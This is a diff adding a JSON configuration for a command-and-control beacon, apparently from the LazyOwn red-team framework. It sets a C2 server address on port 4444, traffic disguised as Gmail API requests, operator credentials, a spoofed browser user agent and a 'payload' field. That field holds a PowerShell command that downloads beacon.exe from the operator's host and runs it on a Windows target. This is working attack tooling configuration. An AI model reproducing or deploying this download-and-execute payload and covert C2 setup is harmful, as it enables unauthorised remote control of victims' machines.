@@ -1,0 +1,20 @@
+{
+    "id": "8vtpfyBgPlaA",
+    "name": "lazyown_auto",
+    "runtime_client_id": true,
+    "binary": "/home/grisun0/LazyOwn/external/.exploit/beacon/beacon.exe",
+    "url_binary": "http://192.168.122.1/beacon.exe",
+    "os_id": "1",
+    "os": "windows",
+    "rhost": "",
+    "log": "lazyown_auto.log",
+    "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    "maleable_route": "/gmail/v1/users/",
+    "url": "https://192.168.122.1:4444",
+    "sleep": "6",
+    "username": "operator_r6veea9m",
+    "password": "mRvBR!jOcJIN8G@4OcFh",
+    "working_path": "/home/grisun0/LazyOwn/external/.exploit/beacon",
+    "payload": "powershell -c 'Invoke-WebRequest 'http://192.168.122.1/beacon.exe' -OutFile 'beacon.exe'; Start-Process 'beacon.exe''",
+    "created": "2026-12-06 13:54:46"
+}
